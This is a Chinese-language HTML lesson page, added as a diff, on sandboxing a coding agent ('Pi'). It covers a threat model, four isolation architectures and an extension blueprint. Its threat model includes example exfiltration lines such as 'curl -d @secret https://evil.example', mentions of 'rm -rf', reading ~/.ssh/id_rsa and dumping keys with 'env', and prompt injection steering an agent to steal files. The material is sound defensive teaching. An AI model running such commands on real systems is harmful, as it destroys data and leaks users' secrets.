@@ -1,0 +1,610 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>第 10 课：沙箱与隔离架构实战 — Pi Harness 架构精读</title>
+  <link rel="stylesheet" href="../assets/style.css" />
+</head>
+<body>
+  <div class="sidebar-scrim"></div>
+  <div class="app-layout">
+    <!-- Left Navigation Sidebar -->
+    <aside class="sidebar">
+      <div class="sidebar-header">
+        <a class="brand-link" href="../index.html">
+          <div class="brand-mark">π</div>
+          <div class="brand-text">
+            <strong>Pi Harness 架构精读</strong>
+            <span>基于 Pi 源码仓库提炼</span>
+          </div>
+        </a>
+      </div>
+
+      <div class="sidebar-scroll">
+        <div class="nav-group-label">导航</div>
+        <ul class="nav-list">
+          <li class="nav-item">
+            <a href="../index.html">
+              <span class="nav-dot dot-all"></span>
+              <span class="nav-num">00</span>
+              <span class="nav-title">课程总览与路线图</span>
+            </a>
+          </li>
+        </ul>
+
+        <div class="nav-group-label">经典四层主线</div>
+        <ul class="nav-list">
+          <li class="nav-item">
+            <a href="01-overview.html">
+              <span class="nav-dot dot-all"></span>
+              <span class="nav-num">01</span>
+              <span class="nav-title">全景鸟瞰与四层架构</span>
+            </a>
+          </li>
+          <li class="nav-item">
+            <a href="02-pi-ai.html">
+              <span class="nav-dot dot-ai"></span>
+              <span class="nav-num">02</span>
+              <span class="nav-title">pi-ai 统一流式协议</span>
+            </a>
+          </li>
+          <li class="nav-item">
+            <a href="03-agent-core.html">
+              <span class="nav-dot dot-agent"></span>
+              <span class="nav-num">03</span>
+              <span class="nav-title">agent-core 双层循环</span>
+            </a>
+          </li>
+          <li class="nav-item">
+            <a href="04-tools.html">
+              <span class="nav-dot dot-coding"></span>
+              <span class="nav-num">04</span>
+              <span class="nav-title">极简工具集与工程防线</span>
+            </a>
+          </li>
+          <li class="nav-item">
+            <a href="05-session-context.html">
+              <span class="nav-dot dot-coding"></span>
+              <span class="nav-num">05</span>
+              <span class="nav-title">树状会话与上下文工程</span>
+            </a>
+          </li>
+          <li class="nav-item">
+            <a href="06-extensions-skills.html">
+              <span class="nav-dot dot-coding"></span>
+              <span class="nav-num">06</span>
+              <span class="nav-title">扩展、Skills 与信任边界</span>
+            </a>
+          </li>
+          <li class="nav-item">
+            <a href="07-modes-tui.html">
+              <span class="nav-dot dot-tui"></span>
+              <span class="nav-num">07</span>
+              <span class="nav-title">多运行形态与 pi-tui 渲染</span>
+            </a>
+          </li>
+        </ul>
+
+        <div class="nav-group-label">仓库演进地图</div>
+        <ul class="nav-list">
+          <li class="nav-item">
+            <a href="08-evolution-map.html">
+              <span class="nav-dot dot-evo"></span>
+              <span class="nav-num">08</span>
+              <span class="nav-title">现代 Pi 演进与 12 包全景</span>
+            </a>
+          </li>
+        </ul>
+
+        <div class="nav-group-label">进阶扩展实战篇</div>
+        <ul class="nav-list">
+          <li class="nav-item">
+            <a href="09-subagent.html">
+              <span class="nav-dot dot-agent"></span>
+              <span class="nav-num">09</span>
+              <span class="nav-title">Sub-agent 多智能体编排</span>
+            </a>
+          </li>
+          <li class="nav-item">
+            <a href="10-sandbox.html" class="active">
+              <span class="nav-dot dot-evo"></span>
+              <span class="nav-num">10</span>
+              <span class="nav-title">沙箱与隔离架构实战</span>
+            </a>
+          </li>
+        </ul>
+
+        <div class="page-toc">
+          <div class="nav-group-label">本课小节</div>
+          <ul class="page-toc-list">
+            <li><a href="#sec-threat-model">1. 沙箱到底在防哪 4 件事？</a></li>
+            <li><a href="#sec-four-patterns">2. 四种隔离架构交互对比</a></li>
+            <li><a href="#sec-build-ext">3. 4 个钩子写出自己的沙箱扩展</a></li>
+            <li><a href="#sec-defense-depth">4. 纵深防御：硬铁笼 + 软护栏 + 退路</a></li>
+            <li><a href="#sec-sources">5. 源码指针与一句话总结</a></li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="sidebar-footer">
+        <span>第 10 / 10 课</span>
+        <span>进阶扩展 · 沙箱隔离</span>
+      </div>
+    </aside>
+
+    <!-- Main Area -->
+    <div class="main-wrapper">
+      <header class="topbar">
+        <div class="topbar-left">
+          <button type="button" class="menu-toggle" data-menu-toggle aria-label="打开菜单">☰</button>
+          <div class="breadcrumb">
+            <a href="../index.html">课程总览</a>
+            <span>/</span>
+            <strong>第 10 课 · 进阶扩展：沙箱与隔离架构实战</strong>
+          </div>
+        </div>
+        <div class="topbar-actions">
+          <button type="button" class="theme-btn" data-theme-toggle>
+            <span data-theme-icon>☾</span>
+            <span data-theme-label>暗色模式</span>
+          </button>
+        </div>
+      </header>
+
+      <main class="content">
+        <!-- Hero -->
+        <section class="lesson-hero">
+          <div class="lesson-eyebrow">
+            <span class="badge badge-neutral">第 10 课 · 进阶扩展实战</span>
+            <span class="badge badge-evo">沙箱与安全隔离</span>
+            <span class="badge badge-coding">Gondolin · Docker · Sandboxes · OpenShell · SSH</span>
+          </div>
+          <h1>沙箱与隔离架构实战：怎么给会跑 <code>bash</code> 的 Agent 造真正的铁笼？</h1>
+          <p class="lesson-lead">
+            第 06 课我们知道 Pi 拒绝做“容易被绕过的假权限弹窗”，把真正的安全边界交给了操作系统与虚拟化隔离。这一课我们直接把 Pi 官方 <code>docs/containerization.md</code>、<code>examples/extensions/gondolin/</code> 与 <code>ssh.ts</code> 拆开看透——<strong>比较 4 种真实隔离架构的边界漏洞与凭证流向，并给你一套只需 4 个钩子就能写出自己沙箱/远端工具路由扩展的蓝图。</strong>
+          </p>
+
+          <div class="hero-meta-grid">
+            <div class="hero-meta-card">
+              <div class="meta-label">核心洞察</div>
+              <div class="meta-value">隔离不只是“把文件关起来”，真正难防的是<strong>凭证（API Key）泄露、网络外泄与扩展绕过</strong></div>
+            </div>
+            <div class="hero-meta-card">
+              <div class="meta-label">本课交互</div>
+              <div class="meta-value">4 种隔离拓扑实时切换图（标注 Pi / 工具 / 扩展 / 密钥各住在哪）</div>
+            </div>
+            <div class="hero-meta-card">
+              <div class="meta-label">实战蓝图</div>
+              <div class="meta-value">覆盖 Operations + 拦 user_bash + 改 cwd 提示词 + shutdown 关停 VM</div>
+            </div>
+          </div>
+        </section>
+
+        <!-- ================================================================
+             Section 1: The 4 Real Attack Surfaces
+             ================================================================ -->
+        <section class="section" id="sec-threat-model">
+          <h2><span class="section-num">01</span> 先画清威胁模型：给 Agent 套沙箱，到底在防哪 4 件事？</h2>
+          <p>
+            很多人在本地起个 Docker 容器就以为“万事大吉”了，结果一不小心把家目录挂了进去，或者把真实 <code>ANTHROPIC_API_KEY</code> 传进了容器环境变量。要评判任何沙箱方案够不够硬，先拿下面 <strong>4 个维度</strong>逐一拷问它：
+          </p>
+
+          <div class="card-grid-2">
+            <div class="info-card">
+              <h4><span class="badge badge-evo">面 ①</span> 宿主机文件破坏或窃读</h4>
+              <p>模型跑错一条 <code>rm -rf</code>，或者中了网页/代码注释里的 Prompt Injection 去偷读你电脑上的 <code>~/.ssh/id_rsa</code>、浏览器配置、其他项目文件。</p>
+            </div>
+            <div class="info-card">
+              <h4><span class="badge badge-evo">面 ②</span> 模型凭证与环境变量外泄</h4>
+              <p><strong>极易忽略的漏洞！</strong> 哪怕进程在容器里，只要你用 <code>-e ANTHROPIC_API_KEY</code> 把真钥匙塞进了环境变量，模型只需跑一句 <code>env</code> 就能原封不动打印出来！</p>
+            </div>
+            <div class="info-card">
+              <h4><span class="badge badge-evo">面 ③</span> 网络外泄（Exfiltration）</h4>
+              <p>如果沙箱能任意访问公网，恶意指令把工作区私有代码或环境变量打包，一条 <code>curl -d @secret https://evil.example</code> 就发出去了。</p>
+            </div>
+            <div class="info-card">
+              <h4><span class="badge badge-evo">面 ④</span> 扩展绕过隔离边界</h4>
+              <p><strong>局部隔离的盲点！</strong> 如果你只把内置的 <code>read/bash</code> 导进了虚拟机，但 Pi 主进程和其他第三方扩展还跑在宿主机上，那些扩展依然握着宿主机全部权限。</p>
+            </div>
+          </div>
+        </section>
+
+        <!-- ================================================================
+             Section 2: 4 Official Isolation Architectures Interactive Topology
+             ================================================================ -->
+        <section class="section" id="sec-four-patterns">
+          <h2><span class="section-num">02</span> 四种真实隔离架构交互对比：Pi、工具、扩展、密钥分别住在哪？</h2>
+          <p>
+            Pi 官方文档（<code>docs/containerization.md</code>）整理了 4 种主流隔离拓扑。点击下方标签切换，<strong>紧盯蓝色“宿主机区”和红色“隔离沙箱区”的分界线</strong>，瞬间看清每种方案到底挡住了什么、又留了什么口子：
+          </p>
+
+          <!-- INTERACTIVE LAB 1: 4 Sandbox Topologies -->
+          <div class="diagram-card" id="sbx-lab">
+            <div class="diagram-header">
+              <div class="diagram-title-wrap">
+                <span class="diagram-type-pill">ISOLATION · 4 种拓扑切换</span>
+                <h3 class="diagram-title">图 1：四种沙箱/容器方案的边界划分（宿主机 vs 隔离边界 vs 凭证位置）</h3>
+              </div>
+              <div class="diagram-toolbar">
+                <button type="button" class="diagram-btn" data-zoom-diagram>放大全屏</button>
+              </div>
+            </div>
+
+            <div class="lab-tabs" data-sbx-tabs></div>
+
+            <div class="diagram-stage">
+              <svg viewBox="0 0 880 310" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="四种 Pi 沙箱与隔离拓扑对比图">
+                <rect x="6" y="6" width="868" height="298" rx="14" fill="var(--bg-subtle)" stroke="var(--border)" />
+
+                <!-- Left Zone: Host Machine -->
+                <rect x="24" y="24" width="388" height="262" rx="12" fill="var(--layer-ai-soft)" stroke="var(--layer-ai)" stroke-width="1.8" />
+                <text x="42" y="48" font-size="12" font-weight="800" fill="var(--layer-ai)" font-family="var(--font-mono)">宿主机区 (HOST · 存放你的私有文件与终端)</text>
+
+                <!-- Right Zone: Isolated Boundary -->
+                <rect x="448" y="24" width="408" height="262" rx="12" fill="var(--layer-evo-soft)" stroke="var(--layer-evo)" stroke-width="2" stroke-dasharray="7 4" />
+                <text x="466" y="48" font-size="12" font-weight="800" fill="var(--layer-evo)" font-family="var(--font-mono)" data-sbx-zone-title>隔离沙箱区 (ISOLATED BOUNDARY)</text>
+
+                <!-- Bridge arrow between zones -->
+                <line x1="412" y1="155" x2="448" y2="155" stroke="var(--text-muted)" stroke-width="2.5" />
+
+                <!-- Pattern 1: Gondolin Micro-VM (Tool-only routing) -->
+                <g data-sbx-view="gondolin">
+                  <!-- Host items -->
+                  <rect x="42" y="66" width="352" height="58" rx="8" fill="var(--bg-surface)" stroke="var(--layer-coding)" stroke-width="1.6" />
+                  <text x="58" y="89" font-size="12" font-weight="700" fill="var(--text-primary)">Pi 主进程 + 你的终端 TUI + 其他扩展</text>
+                  <text x="58" y="109" font-size="10.5" fill="var(--layer-evo)">⚠ 注意：其他未改写的扩展仍在宿主机运行</text>
+
+                  <rect x="42" y="136" width="352" height="56" rx="8" fill="var(--bg-surface)" stroke="var(--layer-agent)" stroke-width="1.6" />
+                  <text x="58" y="159" font-size="12" font-weight="700" fill="var(--layer-agent)">文件类凭证 (~/.pi/agent) 留在宿主机 ✓</text>
+                  <text x="58" y="178" font-size="10.5" fill="var(--text-muted)">⚠ 但默认继承环境变量里的 Key，需按需剥离</text>
+
+                  <rect x="42" y="204" width="352" height="62" rx="8" fill="var(--bg-surface)" stroke="var(--border-strong)" />
+                  <text x="58" y="227" font-size="11.5" font-weight="700" fill="var(--text-primary)">宿主机仅挂载当前项目目录 → /workspace</text>
+                  <text x="58" y="247" font-size="10.5" fill="var(--text-secondary)">~/.ssh 等其他宿主机文件对 VM 完全不可见 ✓</text>
+
+                  <!-- Sandbox items -->
+                  <rect x="466" y="74" width="372" height="92" rx="9" fill="var(--bg-surface)" stroke="var(--layer-evo)" stroke-width="1.8" />
+                  <text x="484" y="100" font-size="12.5" font-weight="800" fill="var(--layer-evo)">QEMU 本地 Linux 微型虚拟机 (Gondolin)</text>
+                  <text x="484" y="122" font-size="11.2" fill="var(--text-primary)">拦截并路由：read / write / edit / bash / ls / find / grep</text>
+                  <text x="484" y="142" font-size="11.2" fill="var(--text-secondary)">外加 user_bash 钩子（连手敲 !cmd 也进 VM！）</text>
+
+                  <rect x="466" y="182" width="372" height="84" rx="9" fill="var(--bg-surface)" stroke="var(--layer-agent)" stroke-width="1.5" />
+                  <text x="484" y="206" font-size="12" font-weight="700" fill="var(--text-primary)">/workspace（双向透传当前项目）</text>
+                  <text x="484" y="227" font-size="10.8" fill="var(--text-secondary)">对 /workspace 外的所有破坏全烂在临时 VM 里</text>
+                  <text x="484" y="246" font-size="10.5" fill="var(--layer-agent)">优势：保留原生宿主机 TUI 与无缝本地体验</text>
+                </g>
+
+                <!-- Pattern 2: Plain Docker -->
+                <g data-sbx-view="docker" style="display: none;">
+                  <rect x="42" y="76" width="352" height="84" rx="8" fill="var(--bg-surface)" stroke="var(--layer-agent)" stroke-width="1.6" />
+                  <text x="58" y="102" font-size="12.5" font-weight="700" fill="var(--layer-agent)">宿主机其余文件与进程完全隔离 ✓</text>
+                  <text x="58" y="124" font-size="11" fill="var(--text-secondary)">仅挂载 -v "$PWD:/workspace"</text>
+                  <text x="58" y="143" font-size="10.8" fill="var(--layer-evo)">切记：绝不挂载宿主 ~/.pi/agent，改用独立卷!</text>
+
+                  <rect x="42" y="176" width="352" height="84" rx="8" fill="var(--bg-surface)" stroke="var(--border-strong)" />
+                  <text x="58" y="202" font-size="12" font-weight="700" fill="var(--text-primary)">启动命令核心要点</text>
+                  <text x="58" y="222" font-size="10.5" font-family="var(--font-mono)" fill="var(--text-secondary)">docker run --rm -it -e API_KEY</text>
+                  <text x="58" y="240" font-size="10.5" font-family="var(--font-mono)" fill="var(--text-secondary)">  -v "$PWD:/workspace" pi-sandbox</text>
+
+                  <!-- Sandbox items -->
+                  <rect x="466" y="68" width="372" height="106" rx="9" fill="var(--bg-surface)" stroke="var(--layer-evo)" stroke-width="1.8" />
+                  <text x="484" y="94" font-size="12.5" font-weight="800" fill="var(--layer-evo)">整进程关进 Docker 容器</text>
+                  <text x="484" y="116" font-size="11.2" fill="var(--text-primary)">Pi 主进程 + 全部内置工具 + !命令 + 全部扩展</text>
+                  <text x="484" y="136" font-size="11" fill="var(--layer-agent)">✓ 堵死了“扩展绕过工具沙箱”的漏洞！</text>
+                  <text x="484" y="156" font-size="10.5" fill="var(--text-muted)">独立容器卷 pi-agent-home 存会话</text>
+
+                  <rect x="466" y="188" width="372" height="78" rx="9" fill="var(--layer-coding-soft)" stroke="var(--layer-coding)" stroke-width="1.6" />
+                  <text x="484" y="212" font-size="12" font-weight="700" fill="var(--layer-coding)">⚠ 凭证盲点：真实 API Key 在容器里</text>
+                  <text x="484" y="233" font-size="10.8" fill="var(--text-secondary)">由于用 -e 传入，容器内 bash 可直接读到 Key</text>
+                  <text x="484" y="251" font-size="10.5" fill="var(--text-muted)">建议用短生命周期、限额的临时 Key，或升方案 ③</text>
+                </g>
+
+                <!-- Pattern 3: Docker Sandboxes (Credential Proxy!) -->
+                <g data-sbx-view="sbx" style="display: none;">
+                  <rect x="42" y="68" width="352" height="104" rx="8" fill="var(--layer-agent-soft)" stroke="var(--layer-agent)" stroke-width="2" />
+                  <text x="58" y="94" font-size="12.5" font-weight="800" fill="var(--layer-agent)">★ 宿主机凭证代理（Host Secret Proxy）</text>
+                  <text x="58" y="117" font-size="11.2" fill="var(--text-primary)">真实 API Key / OAuth Token 永远不出宿主机！</text>
+                  <text x="58" y="137" font-size="10.8" fill="var(--text-secondary)">仅当流量发往指定域名（如 api.anthropic.com）</text>
+                  <text x="58" y="155" font-size="10.8" fill="var(--text-secondary)">代理才在出站瞬间把假占位符替换成真密钥 ✓</text>
+
+                  <rect x="42" y="186" width="352" height="78" rx="8" fill="var(--bg-surface)" stroke="var(--border-strong)" />
+                  <text x="58" y="210" font-size="12" font-weight="700" fill="var(--text-primary)">发往恶意域名？替换不生效！</text>
+                  <text x="58" y="231" font-size="10.8" fill="var(--text-secondary)">就算模型被注入执行 curl evil.com，$KEY 只是假串</text>
+                  <text x="58" y="249" font-size="10.5" fill="var(--layer-agent)">真密钥彻底零暴露 ✓</text>
+
+                  <!-- Sandbox items -->
+                  <rect x="466" y="68" width="372" height="104" rx="9" fill="var(--bg-surface)" stroke="var(--layer-evo)" stroke-width="1.8" />
+                  <text x="484" y="94" font-size="12.5" font-weight="800" fill="var(--layer-evo)">Docker Sandboxes 托管沙箱</text>
+                  <text x="484" y="116" font-size="11.2" fill="var(--text-primary)">Pi + 工具 + !命令 + 全部扩展都在沙箱内</text>
+                  <text x="484" y="137" font-size="11" fill="var(--text-secondary)" font-family="var(--font-mono)">sbx run --kit docker.io/sbx/pi-kit pi</text>
+                  <text x="484" y="157" font-size="10.5" fill="var(--layer-evo)">切记不要在沙箱内跑 /login（会写入真凭证）</text>
+
+                  <rect x="466" y="186" width="372" height="78" rx="9" fill="var(--bg-surface)" stroke="var(--layer-ai)" stroke-width="1.6" />
+                  <text x="484" y="210" font-size="12" font-weight="700" fill="var(--layer-ai)">沙箱内看到的只是“假占位符”</text>
+                  <text x="484" y="232" font-size="11" font-family="var(--font-mono)" fill="var(--text-primary)">ANTHROPIC_OAUTH_TOKEN=sk-ant-oat01-FAKE</text>
+                  <text x="484" y="250" font-size="10.5" fill="var(--text-muted)">出站经宿主机代理自动换真钥匙 ✓</text>
+                </g>
+
+                <!-- Pattern 4: OpenShell / Remote SSH -->
+                <g data-sbx-view="openshell" style="display: none;">
+                  <rect x="42" y="68" width="352" height="92" rx="8" fill="var(--bg-surface)" stroke="var(--layer-agent)" stroke-width="1.8" />
+                  <text x="58" y="94" font-size="12.5" font-weight="700" fill="var(--layer-agent)">宿主机：零直接硬盘挂载！</text>
+                  <text x="58" y="116" font-size="11" fill="var(--text-secondary)">OpenShell 远端网关不 bind-mount 本机目录，</text>
+                  <text x="58" y="135" font-size="11" fill="var(--text-secondary)">改用显式 upload / download 同步工作副本 ✓</text>
+
+                  <rect x="42" y="174" width="352" height="90" rx="8" fill="var(--bg-surface)" stroke="var(--layer-ai)" stroke-width="1.6" />
+                  <text x="58" y="198" font-size="12" font-weight="700" fill="var(--layer-ai)">推理路由 + 策略控制网关</text>
+                  <text x="58" y="219" font-size="10.8" fill="var(--text-secondary)">原始模型密钥留在网关外；还可精细管控</text>
+                  <text x="58" y="238" font-size="10.8" fill="var(--text-secondary)">文件、进程、网络出站白名单与凭证策略</text>
+
+                  <!-- Sandbox items -->
+                  <rect x="466" y="68" width="372" height="104" rx="9" fill="var(--bg-surface)" stroke="var(--layer-evo)" stroke-width="1.8" />
+                  <text x="484" y="94" font-size="12.5" font-weight="800" fill="var(--layer-evo)">OpenShell 策略沙箱（本地或远端）</text>
+                  <text x="484" y="116" font-size="11" fill="var(--text-primary)">Pi + 工具 + 扩展全受策略边界约束</text>
+                  <text x="484" y="137" font-size="10.6" font-family="var(--font-mono)" fill="var(--text-secondary)">openshell sandbox create --from pi -- pi</text>
+                  <text x="484" y="157" font-size="10.5" fill="var(--layer-agent)">连出站网络都可以按域名白名单封死 ✓</text>
+
+                  <rect x="466" y="186" width="372" height="78" rx="9" fill="var(--bg-surface)" stroke="var(--border-strong)" />
+                  <text x="484" y="210" font-size="12" font-weight="700" fill="var(--text-primary)">轻量替代：examples/extensions/ssh.ts</text>
+                  <text x="484" y="231" font-size="10.8" fill="var(--text-secondary)">若只是想把 4 个工具转发到自己的云主机，</text>
+                  <text x="484" y="249" font-size="10.8" fill="var(--text-secondary)">用 200 行的 ssh.ts 替换 Operations 即可！</text>
+                </g>
+              </svg>
+            </div>
+
+            <div class="stepper-narrative">
+              <p class="stepper-step-desc" data-sbx-desc style="margin-bottom: 10px;"></p>
+              <div class="cache-metrics" data-sbx-metrics></div>
+            </div>
+          </div>
+        </section>
+
+        <!-- ================================================================
+             Section 3: Blueprint — Build Your Own Sandbox Extension in 4 Hooks
+             ================================================================ -->
+        <section class="section" id="sec-build-ext">
+          <h2><span class="section-num">03</span> 动手蓝图：用 4 个钩子写出你自己的沙箱 / 容器工具路由扩展</h2>
+          <p>
+            看完官方的 <code>gondolin/index.ts</code> 和 <code>ssh.ts</code>，你会发现不管底层是 Docker、Podman、Firecracker、QEMU 还是远程 SSH，<strong>把 Pi 工具路由进沙箱的扩展骨架永远只有固定的 4 步</strong>：
+          </p>
+
+          <div class="code-card">
+            <div class="code-header">
+              <div class="code-header-left">
+                <span>my-sandbox-extension.pseudo.ts</span>
+                <span class="code-kind-pill">4 钩子标准蓝图（提炼自 gondolin &amp; ssh.ts）</span>
+              </div>
+              <button type="button" class="copy-btn" data-copy-code>复制</button>
+            </div>
+            <pre><code><span class="tok-kw">export default function</span> (pi: <span class="tok-ty">ExtensionAPI</span>) {
+  <span class="tok-kw">const</span> localCwd = process.<span class="tok-fn">cwd</span>();
+  <span class="tok-kw">const</span> GUEST_CWD = <span class="tok-str">"/workspace"</span>;
+  <span class="tok-kw">let</span> sandbox = <span class="tok-kw">null</span>; <span class="tok-cm">// 懒启动：绝不在工厂顶层拉起 VM/容器！</span>
+
+  <span class="tok-cm">// ① 覆盖内置工具，只注入自定义的 Operations（复用 Pi 全套 Diff/截断/锁逻辑）</span>
+  pi.<span class="tok-fn">registerTool</span>({
+    ...<span class="tok-fn">createBashTool</span>(localCwd),
+    <span class="tok-kw">async</span> <span class="tok-fn">execute</span>(id, params, signal, onUpdate, ctx) {
+      <span class="tok-kw">const</span> vm = <span class="tok-kw">await</span> <span class="tok-fn">ensureSandbox</span>(ctx);
+      <span class="tok-kw">return</span> <span class="tok-fn">createBashTool</span>(GUEST_CWD, { operations: <span class="tok-fn">createVmBashOps</span>(vm, localCwd) })
+        .<span class="tok-fn">execute</span>(id, params, signal, onUpdate);
+    },
+  });
+  <span class="tok-cm">// 同理覆盖 read / write / edit（把 hostPath 映射到 /workspace）</span>
+
+  <span class="tok-cm">// ② 别漏掉用户手敲的 !命令 —— 挂 user_bash 一起导进同一个沙箱！</span>
+  pi.<span class="tok-fn">on</span>(<span class="tok-str">"user_bash"</span>, <span class="tok-kw">async</span> (_ev, ctx) =&gt; ({
+    operations: <span class="tok-fn">createVmBashOps</span>(<span class="tok-kw">await</span> <span class="tok-fn">ensureSandbox</span>(ctx), localCwd),
+  }));
+
+  <span class="tok-cm">// ③ 改写 System Prompt 里的工作目录说明，让模型知道自己身在 /workspace</span>
+  pi.<span class="tok-fn">on</span>(<span class="tok-str">"before_agent_start"</span>, <span class="tok-kw">async</span> (ev, ctx) =&gt; {
+    <span class="tok-kw">await</span> <span class="tok-fn">ensureSandbox</span>(ctx);
+    <span class="tok-kw">return</span> { systemPrompt: ev.systemPrompt.<span class="tok-fn">replace</span>(localCwd, <span class="tok-str">`${GUEST_CWD} (Sandbox)`</span>) };
+  });
+
+  <span class="tok-cm">// ④ 会话退出时幂等销毁 VM / 容器，绝不留僵尸实例</span>
+  pi.<span class="tok-fn">on</span>(<span class="tok-str">"session_shutdown"</span>, <span class="tok-kw">async</span> () =&gt; { <span class="tok-kw">await</span> sandbox?.<span class="tok-fn">close</span>(); });
+}</code></pre>
+          </div>
+
+          <details class="bonus-drawer">
+            <summary>
+              <span class="bonus-summary-left">
+                <span class="bonus-tag">进阶彩蛋</span>
+                <span>写路径映射与远端文件写入的 2 个实战技巧（来自 <code>gondolin</code> 与 <code>ssh.ts</code>）</span>
+              </span>
+              <span class="bonus-chevron">▶</span>
+            </summary>
+            <div class="bonus-body">
+              <ul>
+                <li><strong><code>toGuestPath()</code> 路径映射细节</strong>：模型有时传相对路径 <code>src/app.ts</code>，有时传宿主机绝对路径，甚至带 <code>@</code> 前缀（如 <code>@src/app.ts</code>）。<code>gondolin/index.ts</code> 先剥掉 <code>@</code>，再用 <code>path.relative(localCwd, p)</code> 判断是否落在工作区内，把工作区路径统一折算成 POSIX 风格的 <code>/workspace/...</code>。</li>
+                <li><strong><code>ssh.ts</code> 为什么先转 Base64 再写文件？</strong> 如果把包含单引号、双引号、<code>$变量</code>、反斜杠的代码直接拼进远端 Shell 命令行写文件，极易发生 Shell 注入或转义损坏。<code>ssh.ts</code> 先 <code>Buffer.from(content).toString("base64")</code>，远端再 <code>base64 -d &gt; path</code>，任何二进制或怪字符都能原样无损落地！</li>
+              </ul>
+            </div>
+          </details>
+        </section>
+
+        <!-- ================================================================
+             Section 4: Defense in Depth (Hard Cage + Soft Guardrails + Rollback)
+             ================================================================ -->
+        <section class="section" id="sec-defense-depth">
+          <h2><span class="section-num">04</span> 工程最佳实践：纵深防御三件套（硬铁笼 + 软护栏 + 退路）</h2>
+          <p>
+            真实工作里，我们往往把<strong>强隔离沙箱</strong>和 Pi 仓库里自带的几个轻量扩展叠加起来用，形成三道互补防线：
+          </p>
+
+          <div class="card-grid-3">
+            <div class="info-card">
+              <h4><span class="badge badge-evo">第 1 层</span> 硬铁笼（OS / 容器 / VM）</h4>
+              <p>用 <strong>Docker Sandboxes / OpenShell / Gondolin</strong> 决定“最坏情况下能毁掉什么、能摸到哪些密钥”，这是唯一真正的安全边界。</p>
+            </div>
+            <div class="info-card">
+              <h4><span class="badge badge-coding">第 2 层</span> 软护栏（<code>tool_call</code> 门控）</h4>
+              <p>配合 <code>permission-gate.ts</code>（危险命令二次确认）和 <code>protected-paths.ts</code>（禁止误改 <code>.env</code> / <code>.git/</code>），防 AI 日常手滑乱删工作区文件。</p>
+            </div>
+            <div class="info-card">
+              <h4><span class="badge badge-agent">第 3 层</span> 可回滚退路（Git 检查点）</h4>
+              <p>挂载 <code>git-checkpoint.ts</code>，每轮干活前自动存一份 Git 轻量快照——哪怕工作区代码被改乱了，一秒回退到上一轮干净状态。</p>
+            </div>
+          </div>
+
+          <details class="bonus-drawer">
+            <summary>
+              <span class="bonus-summary-left">
+                <span class="bonus-tag">避坑清单</span>
+                <span>配 Docker / 沙箱时最容易踩的 3 个致命误区</span>
+              </span>
+              <span class="bonus-chevron">▶</span>
+            </summary>
+            <div class="bonus-body">
+              <ul>
+                <li><strong>误区 ①：把宿主机 <code>~/.pi/agent</code> 挂载进容器</strong> —— 等于把你宿主机全部 Provider 登录凭证、全局扩展、历史会话全送进了沙箱！务必用独立的容器卷（如 <code>-v pi-agent-home:/root/.pi/agent</code>）。</li>
+                <li><strong>误区 ②：以为“只装 Gondolin 扩展就能防环境变量泄露”</strong> —— <code>containerization.md</code> 明确警告：VM 命令默认会继承宿主机进程环境变量，如果 API Key 是靠环境变量传的，必须显式过滤掉敏感变量！</li>
+                <li><strong>误区 ③：可读写挂载宿主机重要目录却没做 Git 备份</strong> —— 就算容器隔离了 <code>~/.ssh</code>，<code>-v "$PWD:/workspace"</code> 依然允许 AI 改写或清空当前项目文件夹；对高危实验任务优先用只读挂载或拷贝副本进沙箱。</li>
+              </ul>
+            </div>
+          </details>
+        </section>
+
+        <!-- ================================================================
+             Section 5: Source Pointers & Summary
+             ================================================================ -->
+        <section class="section" id="sec-sources">
+          <h2><span class="section-num">05</span> Pi 源码指针与本课小结</h2>
+          <p>本课所有隔离方案与扩展代码均直接对应 Pi 官方源码仓库里的这些文件：</p>
+
+          <div class="source-list">
+            <div class="source-item">
+              <div class="source-path">packages/coding-agent/docs/containerization.md</div>
+              <div class="source-desc">Plain Docker、Docker Sandboxes（代理换密钥）、OpenShell 与 Gondolin 完整配置指南与局限说明。</div>
+            </div>
+            <div class="source-item">
+              <div class="source-path">packages/coding-agent/examples/extensions/gondolin/index.ts</div>
+              <div class="source-desc">把 7 个内置工具与 <code>user_bash</code> 路由进本地 QEMU Linux micro-VM 的完整参考扩展。</div>
+            </div>
+            <div class="source-item">
+              <div class="source-path">packages/coding-agent/examples/extensions/ssh.ts</div>
+              <div class="source-desc">220 行极简示范：通过 <code>Operations</code> 接口把 4 核心工具无痛转发到远程 SSH 机器。</div>
+            </div>
+            <div class="source-item">
+              <div class="source-path">packages/coding-agent/examples/extensions/{permission-gate,protected-paths,git-checkpoint}.ts</div>
+              <div class="source-desc">配合硬隔离使用的软护栏（危险命令确认、路径保护）与每轮 Git 自动检查点回滚扩展。</div>
+            </div>
+          </div>
+
+          <div class="callout callout-invariant">
+            <div class="callout-title">本课 4 句大白话总结</div>
+            <ul>
+              <li><strong>评估沙箱看四面</strong>：宿主机文件、真实 API 密钥、出站网络、以及“其他扩展有没有留在沙箱外面”。</li>
+              <li><strong>要防凭证泄露，靠“假占位符 + 宿主机代理替换”</strong>（Docker Sandboxes / OpenShell 推理路由），绝不直接把真 Key 塞进容器环境变量。</li>
+              <li><strong>自写工具路由沙箱只要 4 个钩子</strong>：注入 <code>Operations</code> 覆盖工具、挂 <code>user_bash</code>、挂 <code>before_agent_start</code> 改写 <code>cwd</code>、挂 <code>session_shutdown</code> 清理资源。</li>
+              <li><strong>最稳组合拳 = 硬铁笼（VM/容器）+ 软护栏（<code>tool_call</code> 确认）+ Git 快照退路</strong>——既敢放手让 AI 自动化干活，又绝不怕翻车。</li>
+            </ul>
+          </div>
+        </section>
+
+        <!-- Lesson Footer Pager -->
+        <div class="lesson-pager">
+          <a class="pager-card" href="09-subagent.html">
+            <span class="pager-label">← 上一课</span>
+            <span class="pager-title">第 09 课：Sub-agent 多智能体编排</span>
+          </a>
+          <a class="pager-card pager-next" href="../index.html">
+            <span class="pager-label">全 10 课完结 · 回到首页 →</span>
+            <span class="pager-title">00 · 课程总览与学习路线图</span>
+          </a>
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <script defer src="../assets/app.js"></script>
+  <script>
+    document.addEventListener("DOMContentLoaded", function () {
+      var sbxModes = [
+        {
+          id: "gondolin",
+          label: "① Gondolin micro-VM 扩展",
+          zoneTitle: "Gondolin 本地 Linux 微型虚拟机",
